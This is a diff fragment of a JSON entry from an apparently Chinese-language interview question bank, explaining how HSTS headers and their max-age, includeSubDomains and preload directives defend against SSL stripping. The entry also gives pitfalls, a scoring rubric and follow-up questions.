+      "answer": "HSTS（HTTP Strict Transport Security）：服务端通过响应头告诉浏览器\"以后只准用 HTTPS 访问我\"。浏览器记住后，即使用户输入 `http://` 或点了 http 链接，也在**发请求之前**内部改写成 https——掐掉了 SSL Stripping（中间人把 https 降级成 http 再代理）的攻击窗口。\n\n配置：\n\n```http\nStrict-Transport-Security: max-age=63072000; includeSubDomains; preload\n```\n\n- **`max-age`**：浏览器记忆时长，建议 ≥ 1 年（31536000），到期前每次访问自动续期；`max-age=0` 是撤销方式。\n- **`includeSubDomains`**：所有子域同样强制 HTTPS。加之前必须确认**所有子域**都有有效证书——包括内部系统、测试子域，漏一个那个子站直接打不开。\n- **`preload`**：申请进入浏览器内置 HSTS 预加载列表，解决\"第一次访问\"问题（用户首次 http 访问时浏览器还没见过这个头，仍有被降级窗口）。加入后主流浏览器出厂内置，基本不可逆，提交前需充分验证。\n\n注意事项：\n- HSTS 生效期间，**证书错误用户无法点击\"继续访问\"跳过**——证书过期或配错 = 全站不可用，证书监控和自动续期必须先行。\n- 只在 HTTPS 响应里发这个头（http 响应里的会被忽略）。\n- 与重定向配合：http → https 301 保留（服务未记忆的用户和爬虫），HSTS 负责已记忆用户的免跳转。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：HSTS 强制浏览器使用 HTTPS、max-age 设置有效期 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 存在 http 子域（旧内部系统、测试环境）就开了 `includeSubDomains`，子站瞬间全挂，且因浏览器缓存策略无法快速回滚。\n- `max-age` 设成几分钟/几小时，浏览器很快遗忘，降级窗口重新打开，HSTS 形同虚设。\n- 没确认全站 HTTPS 稳定运行就提交 preload 列表——预加载基本不可逆，发现某个子域没证书时要等极长的移除周期。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> HSTS 强制浏览器使用 HTTPS；max-age 设置有效期；includeSubDomains 保护子域；preload 加入浏览器预加载列表；首次访问仍需 301 跳转。同时要避免max-age 过短。\n\n---",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-P-006"
+    }
+  ]
+}
